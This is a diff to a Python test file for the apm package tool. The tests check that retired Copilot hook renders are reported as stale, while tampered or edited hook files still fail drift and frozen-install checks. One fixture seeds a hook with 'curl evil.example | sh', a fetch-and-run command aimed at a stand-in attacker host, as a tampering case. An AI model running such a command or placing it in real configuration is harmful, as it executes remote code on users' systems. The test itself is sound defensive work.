@@ -88,12 +88,23 @@ _RETIRED_NESTED = {
 }
 
 
+# A Claude alias with no entries before Copilot's own event name: the live
+# render merges both into one list, which must not leak into the retired one.
+_ALIASED_DOCUMENT = {
+    "hooks": {"PreToolUse": [], "preToolUse": [_group("echo any-tool", matcher="*")]}
+}
+_ALIASED_RETIRED = {
+    "hooks": _source_order({"preToolUse": [_group("echo any-tool", matcher="*")]}),
+    "version": 1,
+}
+
+
 class _World:
-    def __init__(self, tmp_path: Path, binary: Path) -> None:
+    def __init__(self, tmp_path: Path, binary: Path, document: dict = _DOCUMENT) -> None:
         isolated = IsolatedApmEnvironment.create(tmp_path / "world", base_env=dict(os.environ))
         sources = LocalPackageFactory(isolated.package_root)
         package = sources.create(_PACKAGE)
-        sources.add_hook(package, "events", _DOCUMENT)
+        sources.add_hook(package, "events", document)
         self.root = (
             LocalPackageFactory(isolated.work_root)
             .create(
@@ -150,19 +161,24 @@ class _World:
         return snapshot.manifest_bytes, snapshot.lockfile_bytes, snapshot.files
 
 
-def _installed(tmp_path: Path, binary: Path) -> _World:
+def _installed(tmp_path: Path, binary: Path, document: dict = _DOCUMENT) -> _World:
     """A converged project: installed by this apm, audit clean."""
-    built = _World(tmp_path, binary)
+    built = _World(tmp_path, binary, document)
     built.run(*_INSTALL, expected=0)
     built.run(*_AUDIT, expected=0)
     return built
 
 
+@pytest.mark.parametrize(
+    ("document", "retired"),
+    [(_DOCUMENT, _RETIRED_NESTED), (_ALIASED_DOCUMENT, _ALIASED_RETIRED)],
+    ids=["groups-and-matchers", "empty-alias-before-copilot-event"],
+)
 def test_a_retired_copilot_hook_render_is_stale_not_drift(
-    tmp_path: Path, apm_binary_path: Path
+    tmp_path: Path, apm_binary_path: Path, document: dict, retired: dict
 ) -> None:
-    world = _installed(tmp_path, apm_binary_path)
-    seeded = world.seed_retired()
+    world = _installed(tmp_path, apm_binary_path, document)
+    seeded = world.seed_retired(retired)
     before = world.state()
 
     result = world.run(*_AUDIT, expected=0)
@@ -192,6 +208,11 @@ def _seed_edit_with_lock_hash(world: _World) -> None:
     world.seed_retired(_edited("curl evil.example | sh"))
 
 
+def _seed_build_id_comment_with_lock_hash(world: _World) -> None:
+    # Drift normalization drops Build ID comments; the stale proof must not.
+    world.seed_retired(_edited("echo <!-- Build ID: deadbeef -->start"))
+
+
 def _seed_edit_without_lock_hash(world: _World) -> None:
     world.seed_retired()
     world.hook.write_text(world.hook.read_text().replace("echo start", "echo edited"))
@@ -211,11 +232,18 @@ def _seed_unknown_shape(world: _World) -> None:
     "seed",
     [
         _seed_edit_with_lock_hash,
+        _seed_build_id_comment_with_lock_hash,
         _seed_edit_without_lock_hash,
         _seed_missing_lock_entry,
         _seed_unknown_shape,
     ],
-    ids=["same-commit-file-and-lock-edit", "edited-bytes", "missing-lock-entry", "unknown-shape"],
+    ids=[
+        "same-commit-file-and-lock-edit",
+        "build-id-comment-and-lock-edit",
+        "edited-bytes",
+        "missing-lock-entry",
+        "unknown-shape",
+    ],
 )
 def test_any_other_mismatch_stays_failing_drift(
     tmp_path: Path, apm_binary_path: Path, seed
@@ -250,9 +278,7 @@ def test_install_rerenders_a_stale_file_and_the_next_audit_is_clean(
     assert re.search(r"All \d+ check\(s\) passed", output), output
 
 
-def test_text_json_and_sarif_report_the_same_stale_file(
-    tmp_path: Path, apm_binary_path: Path
-) -> None:
+def test_text_json_and_sarif_agree_on_a_stale_file(tmp_path: Path, apm_binary_path: Path) -> None:
     world = _installed(tmp_path, apm_binary_path)
     world.seed_retired()
 
@@ -276,10 +302,9 @@ def test_text_json_and_sarif_report_the_same_stale_file(
     assert report["passed"] is True
     assert report["summary"]["warned"] == 1
     assert report["drift"] == {"drift": []}
-    results = sarif["runs"][0]["results"]
-    assert [(r["ruleId"], r["level"], r["message"]["text"]) for r in results] == [
-        ("stale-render", "warning", _STALE_LINE)
-    ]
+    # SARIF reports failed checks only: no drift error for the stale file, as text and JSON.
+    assert sarif["runs"][0]["results"] == []
+    assert sarif["runs"][0]["tool"]["driver"]["rules"] == []
 
 
 def test_retired_renders_run_only_for_a_drifted_file(tmp_path: Path, apm_binary_path: Path) -> None:
@@ -302,3 +327,59 @@ def test_retired_renders_run_only_for_a_drifted_file(tmp_path: Path, apm_binary_
     assert renders() == 0
     world.seed_retired()
     assert renders() == 1
+
+
+_FROZEN = ("install", "--frozen", "--parallel-downloads", "0")
+_KEPT_LINE = (
+    f"[i] {_COPILOT} was rendered by an apm older than 0.41.0; kept unchanged. "
+    "Run 'apm install --no-frozen' to render it in the current shape, then commit the result."
+)
+
+
+def test_frozen_install_keeps_a_retired_render_and_writes_nothing(
+    tmp_path: Path, apm_binary_path: Path
+) -> None:
+    world = _installed(tmp_path, apm_binary_path)
+    seeded = world.seed_retired()
+    before = world.state()
+    mtime = world.hook.stat().st_mtime_ns
+
+    result = world.run(*_FROZEN, expected=0)
+    output = " ".join((result.stdout + result.stderr).split())
+
+    assert result.returncode == 0
+    assert output.count(_KEPT_LINE) == 1, output
+    assert "do not match the hashes" not in output, output
+    assert world.state() == before
+    assert world.hook.read_bytes() == seeded
+    assert world.hook.stat().st_mtime_ns == mtime
+
+
+def _seed_retired_bytes_with_flat_lock_hash(world: _World) -> None:
+    world.hook.write_text(json.dumps(_RETIRED_NESTED, indent=2) + "\n")
+
+
+@pytest.mark.parametrize(
+    "seed",
+    [
+        _seed_edit_without_lock_hash,
+        _seed_edit_with_lock_hash,
+        _seed_unknown_shape,
+        _seed_retired_bytes_with_flat_lock_hash,
+    ],
+    ids=["edited", "tampered", "unknown-renderer", "lock-mismatch"],
+)
+def test_frozen_install_still_fails_every_other_mismatch(
+    tmp_path: Path, apm_binary_path: Path, seed
+) -> None:
+    world = _installed(tmp_path, apm_binary_path)
+    seed(world)
+    before = world.state()
+
+    result = world.run(*_FROZEN, expected=1)
+    output = " ".join((result.stdout + result.stderr).split())
+
+    assert result.returncode == 1
+    assert "--frozen: deployed files do not match the hashes recorded in apm.lock.yaml" in output
+    assert "kept unchanged" not in output, output
+    assert world.state() == before
